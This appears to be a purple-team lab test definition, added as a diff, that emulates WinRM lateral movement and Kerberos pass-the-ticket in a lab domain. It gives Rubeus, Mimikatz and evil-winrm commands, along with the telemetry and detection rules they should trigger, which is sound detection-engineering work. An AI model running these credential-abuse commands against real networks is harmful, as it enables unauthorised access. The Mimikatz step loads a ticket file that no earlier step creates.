@@ -1,0 +1,33 @@
+id: ADLAB-005
+name: WinRM Lateral Movement and Pass-the-Ticket
+technique: T1021.006
+secondary_techniques:
+  - T1550.003
+tactic: lateral-movement
+tool: evil-winrm / Rubeus / Mimikatz
+objective: Obtain a Kerberos ticket for a lab user, inject it into a new logon session, and open a remote PowerShell session to a member server. Observe wsmprovhost child processes and the type 9 logon artifact.
+destructive: false
+commands:
+  - runner: powershell
+    command: .\Rubeus.exe asktgt /user:labuser /password:LabPassword123! /domain:adlab.local /dc:DC01.adlab.local /ptt
+  - runner: powershell
+    command: .\mimikatz.exe "kerberos::ptt C:\Temp\labuser.kirbi" "exit"
+  - runner: powershell
+    command: Invoke-Command -ComputerName WS01.adlab.local -ScriptBlock { whoami; hostname }
+  - runner: bash
+    command: evil-winrm -i 10.10.10.20 -u labuser -p 'LabPassword123!'
+expected_telemetry:
+  - source: Windows Security
+    event_id: 4624
+    notes: LogonType 9 with LogonProcessName seclogo (alternate-credential / injected ticket logon session)
+  - source: Sysmon
+    event_id: 1
+    notes: wsmprovhost.exe spawning powershell.exe or cmd.exe on WS01
+detections:
+  - winrm_lateral_movement_wsmprovhost
+  - pass_the_ticket_seclogo_logon
+cleanup:
+  - Purge tickets from the attacker session (klist purge) and remove C:\Temp\labuser.kirbi
+references:
+  - https://attack.mitre.org/techniques/T1021/006/
+  - https://attack.mitre.org/techniques/T1550/003/
